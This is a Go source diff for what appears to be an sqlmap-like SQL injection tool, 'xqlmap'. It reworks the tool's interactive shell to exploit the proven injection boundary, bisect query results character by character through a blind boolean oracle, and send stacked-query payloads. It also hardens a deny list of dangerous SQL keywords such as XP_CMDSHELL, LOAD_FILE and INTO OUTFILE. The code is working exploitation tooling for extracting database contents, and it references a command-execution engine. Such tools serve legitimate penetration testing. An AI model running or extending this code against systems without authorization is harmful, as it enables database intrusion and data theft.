@@ -18,14 +18,17 @@ import (
 	"errors"
 	"fmt"
 	"io"
+	"strconv"
 	"strings"
 	"time"
 
 	"github.com/xqlmap/xqlmap/internal/cli"
 	"github.com/xqlmap/xqlmap/internal/detect"
+	"github.com/xqlmap/xqlmap/internal/enum"
 	"github.com/xqlmap/xqlmap/internal/httpx"
 	"github.com/xqlmap/xqlmap/internal/kernel"
 	"github.com/xqlmap/xqlmap/internal/logx"
+	"github.com/xqlmap/xqlmap/internal/payload"
 	"github.com/xqlmap/xqlmap/internal/target"
 )
 
@@ -37,6 +40,9 @@ type Shell struct {
 	Target *target.Target
 	Point  target.Point
 	DBMS   string
+	// Boundary is the injection context detection proved (numeric, quoted,
+	// parenthesised...). Hardcoding a quote here broke every numeric point.
+	Boundary payload.Boundary
 
 	// WriteMode is set by the command-execution engine only: it allows the
 	// statements an execution plan needs (CREATE FUNCTION, DROP, config
@@ -71,12 +77,12 @@ func New(l *logx.Logger, h *httpx.Client, o *cli.Options, t *target.Target, f de
 		dbms = o.DBMS
 	}
 	if dbms == "" {
-		dbms = "mysql"
+		return nil, fmt.Errorf("shell needs a DBMS: fingerprinting did not identify one (use --dbms)")
 	}
 	if d, _, _, err := kernel.NormalizeDialect(dbms); err == nil && d != "" {
 		dbms = d
 	}
-	return &Shell{Log: l, HTTP: h, Opts: o, Target: t, Point: *pt, DBMS: dbms, Out: out}, nil
+	return &Shell{Log: l, HTTP: h, Opts: o, Target: t, Point: *pt, DBMS: dbms, Boundary: payload.TagFor(f.Boundary), Out: out}, nil
 }
 
 // fire sends one payload for the bound parameter.
@@ -93,15 +99,13 @@ func (s *Shell) fire(ctx context.Context, value string) *httpx.Response {
 	return s.HTTP.Do(ctx, s.Target.Method, u, body, extra)
 }
 
-// prepare derives per-query sentinel references from the template itself.
-func (s *Shell) prepare(ctx context.Context, tpl string) error {
-	fill := func(op, ch string) string {
-		return strings.NewReplacer("{i}", "1", "{op}", op, "{ch}", ch).Replace(tpl)
-	}
-	// ASCII() is bounded to 0..255, so <= 0 is false for any real character and
-	// <= 255 is true. Both go through exactly the same code path as the probes.
-	rt := s.fire(ctx, fill("<=", "255"))
-	rf := s.fire(ctx, fill("<=", "0"))
+// prepare derives the true/false reference shapes from predicates that do
+// not depend on the query result. The old sentinels (first char <=255 /
+// <=0) collapsed for empty, NULL, or non-Latin-1 results, so a perfectly
+// good oracle was reported missing.
+func (s *Shell) prepare(ctx context.Context) error {
+	rt := s.fire(ctx, s.Boundary.Inject(s.Point.Value, "1=1"))
+	rf := s.fire(ctx, s.Boundary.Inject(s.Point.Value, "1=2"))
 	if rt.Err != nil || rf.Err != nil {
 		return fmt.Errorf("sentinel probes failed: %v / %v", rt.Err, rf.Err)
 	}
@@ -138,16 +142,17 @@ func (s *Shell) oracle(ctx context.Context, payload string) (bool, error) {
 	return answer, nil
 }
 
-// templateFor wraps a SELECT so that position {i} can be bisected. The dialect
-// decides how the subquery is wrapped (kept in the Rust grammar so quirks live
-// in one place).
+// templateFor wraps a SELECT so that position {i} can be bisected, using
+// the dialect's substring primitive and the proven boundary. The old form
+// hardcoded MySQL ASCII(SUBSTRING(...)) behind a single quote, which is a
+// syntax error on SQLite/Oracle and on numeric injection points.
 func (s *Shell) templateFor(query string) (string, error) {
-	cm := commentFor(s.DBMS)
 	expr := strings.TrimSpace(query)
 	if e, err := kernel.ShellExpr(expr, s.DBMS); err == nil && e != "" {
 		expr = e
 	}
-	return fmt.Sprintf("%s' AND ASCII(SUBSTRING(%s,{i},1)) {op} {ch}%s", s.Point.Value, expr, cm), nil
+	bin := enum.SubstringByteTemplate(s.DBMS, expr)
+	return s.Boundary.Inject(s.Point.Value, bin), nil
 }
 
 // Query runs any SELECT and returns the newline-joined cells.
@@ -165,10 +170,16 @@ func (s *Shell) Query(ctx context.Context, query string) (string, error) {
 	if err != nil {
 		return "", err
 	}
-	if err := s.prepare(ctx, tpl); err != nil {
+	if err := s.prepare(ctx); err != nil {
 		return "", err
 	}
-	res, err := kernel.BlindCells(tpl, 512, "", func(ev kernel.Event) error {
+	maxLen := 4096
+	if v := strings.TrimSpace(s.Opts.Raw["max-len"]); v != "" {
+		if n, err := strconv.Atoi(v); err == nil && n > 0 {
+			maxLen = n
+		}
+	}
+	res, err := kernel.BlindCells(tpl, maxLen, "", func(ev kernel.Event) error {
 		if ev.Type != "oracle" {
 			return nil
 		}
@@ -186,12 +197,27 @@ func (s *Shell) Query(ctx context.Context, query string) (string, error) {
 	}
 	raw, _ := res["raw"].(string)
 	raw = strings.TrimRight(raw, "\x00")
+	if t, _ := res["truncated"].(bool); t {
+		s.Log.Warnf("shell: result truncated at %d chars (--max-len)", maxLen)
+	}
+	if a, _ := res["aborted"].(bool); a {
+		s.Log.Warnf("shell: extraction aborted early; result is partial")
+	}
+	if o, _ := res["outside_alphabet"].(bool); o {
+		s.Log.Warnf("shell: result contains characters outside the extraction alphabet")
+	}
 	// --no-cast is honoured here: the cell is whatever the oracle produced.
 	strategy := "decimal"
 	if s.Opts.HexConvert {
 		strategy = "hex"
 	}
-	raw = castCell(raw, s.Opts.NoCast, strategy)
+	{
+		cells := strings.Split(raw, "\n")
+		for i, c := range cells {
+			cells[i] = castCell(c, s.Opts.NoCast, strategy)
+		}
+		raw = strings.Join(cells, "\n")
+	}
 	if q, ok := res["queries"].(float64); ok {
 		s.Log.Debugf("shell: %d oracle questions", int(q))
 	}
@@ -229,9 +255,10 @@ func (s *Shell) StackTrace(ctx context.Context, stmt string, plan *kernel.OsPlan
 
 	var payload string
 	if isExpression(inner) {
-		payload = fmt.Sprintf("%s'; SELECT '%s'||COALESCE((%s),'')||'%s'%s", s.Point.Value, pre, inner, suf, cm)
+		cell := enum.ConcatExpr(s.DBMS, "'"+pre+"'", "("+inner+")", "'"+suf+"'")
+		payload = fmt.Sprintf("%s%s; SELECT %s%s", s.Point.Value, s.Boundary.Prefix, cell, cm)
 	} else {
-		payload = fmt.Sprintf("%s'; %s%s", s.Point.Value, inner, cm)
+		payload = fmt.Sprintf("%s%s; %s%s", s.Point.Value, s.Boundary.Prefix, inner, cm)
 	}
 	r := s.fire(ctx, payload)
 	if r.Err != nil {
@@ -252,6 +279,9 @@ func (s *Shell) StackTrace(ctx context.Context, stmt string, plan *kernel.OsPlan
 // a COALESCE() and read back.
 func isExpression(stmt string) bool {
 	up := strings.ToUpper(strings.TrimSpace(stmt))
+	if strings.Contains(up, "INTO DUMPFILE") || strings.Contains(up, "INTO OUTFILE") {
+		return false // cannot be wrapped in a scalar subquery
+	}
 	if strings.HasPrefix(up, "SELECT ") || strings.HasPrefix(up, "(") {
 		return true
 	}
@@ -285,16 +315,33 @@ func between(s, pre, suf string) string {
 // looksLikeSelect is a deliberately strict allow-list: the shell cannot be used
 // to modify a target database.
 func looksLikeSelect(q string) bool {
-	upper := strings.ToUpper(strings.TrimSpace(q))
-	upper = strings.TrimLeft(upper, "(")
-	if !strings.HasPrefix(upper, "SELECT") && !strings.HasPrefix(upper, "WITH") && !strings.HasPrefix(upper, "SHOW") {
+	// Normalise first: "INTO/**/OUTFILE" and "INTO\nOUTFILE" must not slip
+	// past a substring blacklist written with single spaces.
+	upper := strings.ToUpper(q)
+	var b strings.Builder
+	lastSpace := true
+	for _, r := range upper {
+		if (r >= 'A' && r <= 'Z') || (r >= '0' && r <= '9') || r == '_' {
+			b.WriteRune(r)
+			lastSpace = false
+		} else if !lastSpace {
+			b.WriteByte(' ')
+			lastSpace = true
+		}
+	}
+	norm := " " + strings.TrimSpace(b.String()) + " "
+	head := strings.TrimSpace(norm)
+	if !strings.HasPrefix(head, "SELECT ") && head != "SELECT" &&
+		!strings.HasPrefix(head, "WITH ") && !strings.HasPrefix(head, "SHOW ") {
 		return false
 	}
 	for _, bad := range []string{
-		" INTO OUTFILE", " INTO DUMPFILE", "DROP ", "DELETE ", "UPDATE ", "INSERT ", "TRUNCATE ",
-		"ALTER ", "CREATE ", "GRANT ", "REVOKE ", "XP_CMDSHELL", "LOAD_FILE", "SHUTDOWN",
+		" INTO OUTFILE ", " INTO DUMPFILE ", " DROP ", " DELETE ", " UPDATE ",
+		" INSERT ", " TRUNCATE ", " ALTER ", " CREATE ", " GRANT ", " REVOKE ",
+		" XP_CMDSHELL ", " LOAD_FILE ", " PG_READ_FILE ", " OPENROWSET ",
+		" SHUTDOWN ", " COPY ",
 	} {
-		if strings.Contains(upper, bad) {
+		if strings.Contains(norm, bad) {
 			return false
 		}
 	}
@@ -361,7 +408,14 @@ func (s *Shell) Run(ctx context.Context, in io.Reader) error {
 func (s *Shell) runPreset(ctx context.Context, kind string) {
 	scope := s.Opts.DB
 	if scope == "" {
-		scope = "public"
+		switch s.DBMS {
+		case "postgresql":
+			scope = "public"
+		case "mssql":
+			scope = "dbo"
+		case "sqlite":
+			scope = "main"
+		}
 	}
 	q, err := kernel.MetadataQuery(kind, s.DBMS, scope, s.Opts.Table)
 	if err != nil || q == "" {
